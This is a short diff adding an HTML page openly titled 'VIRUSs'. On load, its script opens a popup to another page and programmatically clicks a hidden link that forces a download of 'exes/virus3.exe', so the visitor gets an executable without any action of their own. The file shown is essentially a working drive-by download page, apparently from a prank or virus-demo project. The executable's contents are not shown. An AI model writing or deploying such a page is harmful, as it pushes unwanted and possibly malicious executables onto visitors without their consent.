@@ -1,0 +1,19 @@
+<!DOCTYPE html>
+<html>
+    <head>
+        <meta charset="UTF-8"></meta>
+        <title>
+            VIRUSs
+        </title>
+    </head>
+    <script>
+        function O() {
+            window.open("pages/page3.html", "_blank");
+            let a = document.createElement("a");
+            a.href = "exes/virus3.exe"
+            a.download = "virus3.exe"
+            a.click();
+        }
+        window.onload = O();
+    </script>
+</html>
